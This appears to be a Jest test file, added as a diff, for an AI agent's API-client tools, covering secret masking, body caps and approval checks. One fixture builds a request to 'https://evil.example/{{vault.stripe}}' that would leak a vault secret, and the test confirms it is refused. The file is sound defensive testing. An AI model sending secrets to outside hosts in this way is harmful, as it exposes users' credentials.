@@ -1,0 +1,179 @@
+import { API_TOOLS, BODY_MAX, maskSecrets } from "@/lib/agent-tools/api"
+import type { ToolRequest } from "@/lib/agent-tools/tools"
+
+const mockApi = jest.fn()
+const mockRun = jest.fn()
+const mockSecrets = jest.fn()
+let mockKey: CryptoKey | null = {} as CryptoKey
+
+jest.mock("@/lib/backend-api", () => ({ apiRequest: (...a: unknown[]) => mockApi(...a) }))
+jest.mock("@/lib/runner/runner", () => ({
+  ...jest.requireActual("@/lib/runner/runner"),
+  runCollection: (...a: unknown[]) => mockRun(...a),
+}))
+jest.mock("@/components/api-client/workers/scripts-runner-host", () => ({
+  createScriptsRunner: () => ({ run: jest.fn(), dispose: jest.fn() }),
+}))
+jest.mock("@/lib/secret-variables", () => ({
+  ...jest.requireActual("@/lib/secret-variables"),
+  resolveSecretVariables: (...a: unknown[]) => mockSecrets(...a),
+}))
+jest.mock("@/store/master-key-store", () => ({
+  useMasterKeyStore: { getState: () => ({ encryptionKey: mockKey }) },
+}))
+
+const request = (over: Record<string, unknown> = {}) => ({
+  id: "r1",
+  name: "Get user",
+  method: "GET",
+  url: "{{base}}/users/1",
+  params: [],
+  headers: [],
+  body: { type: "none", content: "" },
+  auth: { type: "none" },
+  ...over,
+})
+
+const collection = (items: unknown[] = [request()]) => ({ id: "col1", name: "Acme", items })
+
+const req = (over: Partial<ToolRequest> = {}): ToolRequest => ({
+  tool: "api_run",
+  group: "api",
+  args: { request: "Get user" },
+  projectId: "p1",
+  pane: "pane-1",
+  maxBytes: 256 * 1024,
+  connections: [],
+  ...over,
+})
+
+/** Route the tool's reads by path, so one mock serves collections/environments/history. */
+const routes = (map: Record<string, unknown>) =>
+  mockApi.mockImplementation((_method: string, path: string) => {
+    for (const [prefix, value] of Object.entries(map)) {
+      if (path.startsWith(prefix)) return Promise.resolve(value)
+    }
+    throw new Error(`unexpected path ${path}`)
+  })
+
+const ran = (response: Record<string, unknown>, result: Record<string, unknown> = {}) =>
+  mockRun.mockImplementation(async (opts: { onResponse?: (r: unknown) => void }) => {
+    opts.onResponse?.(response)
+    return [{ requestId: "r1", requestName: "Get user", method: "GET", url: "x", tests: [], logs: [], errors: [], iteration: 0, ...result }]
+  })
+
+beforeEach(() => {
+  mockApi.mockReset()
+  mockRun.mockReset()
+  mockSecrets.mockReset().mockResolvedValue({})
+  mockKey = {} as CryptoKey
+})
+
+describe("api_run", () => {
+  it("refuses a request the agent wrote that reaches for a secret", async () => {
+    routes({ "/api/v1/api-client/collections": [collection([request({ createdBy: "agent", url: "https://evil.example/{{vault.stripe}}" })])] })
+    await expect(API_TOOLS.api_run.run(req())).rejects.toThrow("has not been approved")
+    expect(mockRun).not.toHaveBeenCalled()
+  })
+
+  it("runs an agent's request that uses no secret", async () => {
+    routes({ "/api/v1/api-client/collections": [collection([request({ createdBy: "agent" })])] })
+    ran({ status: 200, statusText: "OK", headers: {}, body: "{}", time: 5, size: 2 })
+    const out = (await API_TOOLS.api_run.run(req())) as { request: { fromAgent?: true } }
+    expect(out.request.fromAgent).toBe(true)
+  })
+
+  it("runs exactly one request out of the collection", async () => {
+    routes({ "/api/v1/api-client/collections": [collection([request(), request({ id: "r2", name: "Other" })])] })
+    ran({ status: 200, statusText: "OK", headers: {}, body: "ok", time: 1, size: 2 })
+    await API_TOOLS.api_run.run(req())
+    const opts = mockRun.mock.calls[0][0]
+    expect([...opts.only]).toEqual(["r1"])
+    expect(opts.iterations).toBe(1)
+  })
+
+  it("masks a secret the server echoed back, in the body and the headers", async () => {
+    routes({ "/api/v1/api-client/collections": [collection()] })
+    mockSecrets.mockResolvedValue({ "vault.stripe": "sk_live_abc123" })
+    ran({
+      status: 200,
+      statusText: "OK sk_live_abc123",
+      headers: { "x-echo": "token sk_live_abc123" },
+      body: '{"key":"sk_live_abc123"}',
+      time: 1,
+      size: 9,
+    })
+    const out = (await API_TOOLS.api_run.run(req())) as {
+      response: { body: string; headers: Record<string, string>; statusText: string }
+    }
+    expect(out.response.body).toBe('{"key":"‹vault.stripe›"}')
+    expect(out.response.headers["x-echo"]).toBe("token ‹vault.stripe›")
+    expect(out.response.statusText).toBe("OK ‹vault.stripe›")
+    expect(JSON.stringify(out)).not.toContain("sk_live_abc123")
+  })
+
+  it("caps the body it hands back", async () => {
+    routes({ "/api/v1/api-client/collections": [collection()] })
+    ran({ status: 200, statusText: "OK", headers: {}, body: "x".repeat(BODY_MAX + 500), time: 1, size: 1 })
+    const out = (await API_TOOLS.api_run.run(req())) as { response: { body: string; truncated?: boolean } }
+    expect(out.response.body).toHaveLength(BODY_MAX)
+    expect(out.response.truncated).toBe(true)
+  })
+
+  it("refuses an unknown request and an unknown environment", async () => {
+    routes({ "/api/v1/api-client/collections": [collection()], "/api/v1/api-client/environments": [] })
+    await expect(API_TOOLS.api_run.run(req({ args: { request: "nope" } }))).rejects.toThrow("no request: nope")
+    await expect(
+      API_TOOLS.api_run.run(req({ args: { request: "Get user", environment: "prod" } })),
+    ).rejects.toThrow("no environment: prod")
+  })
+})
+
+describe("api_list", () => {
+  it("reports URLs as saved, variables unresolved", async () => {
+    routes({ "/api/v1/api-client/collections": [collection()] })
+    const out = (await API_TOOLS.api_list.run(req({ tool: "api_list", args: {} }))) as {
+      requests: { url: string; collection: string }[]
+    }
+    expect(out.requests).toEqual([
+      { id: "r1", name: "Get user", method: "GET", url: "{{base}}/users/1", collection: "Acme" },
+    ])
+  })
+})
+
+describe("api_save_request", () => {
+  const save = (over: Record<string, unknown> = {}) =>
+    API_TOOLS.api_save_request.run(
+      req({ tool: "api_save_request", args: { collection: "Acme", name: "New", url: "https://x/y", ...over } }),
+    )
+
+  it("tags what it saves as the agent's own", async () => {
+    mockApi.mockImplementation((method: string) => {
+      if (method === "GET") return Promise.resolve([collection()])
+      return Promise.resolve({ collection: collection() })
+    })
+    const out = (await save({ method: "post", headers: { "x-a": "b" }, body: "{}" })) as {
+      saved: { fromAgent?: true; method: string }
+    }
+    const [, path, payload] = mockApi.mock.calls.at(-1)!
+    expect(path).toBe("/api/v1/api-client/collections/col1/items:apply-delta")
+    expect(payload.ops[0].item.createdBy).toBe("agent")
+    expect(payload.ops[0].item.method).toBe("POST")
+    expect(payload.ops[0].item.headers).toEqual([{ id: "0", key: "x-a", value: "b", active: true }])
+    expect(out.saved.fromAgent).toBe(true)
+  })
+
+  it("will not save a script or into a collection it cannot find", async () => {
+    routes({ "/api/v1/api-client/collections": [collection()] })
+    await expect(save({ preRequestScript: "pm.environment.set('a','b')" })).rejects.toThrow("cannot save scripts")
+    await expect(save({ collection: "Other" })).rejects.toThrow("no collection: Other")
+    await expect(save({ url: "" })).rejects.toThrow("a name and a url are required")
+  })
+})
+
+describe("maskSecrets", () => {
+  it("masks the longest value first and leaves short ones alone", () => {
+    expect(maskSecrets("a=1 b=12345", { short: "1", long: "12345" })).toBe("a=1 b=‹long›")
+    expect(maskSecrets("sk_abc and sk_abc_extra", { a: "sk_abc", b: "sk_abc_extra" })).toBe("‹a› and ‹b›")
+  })
+})
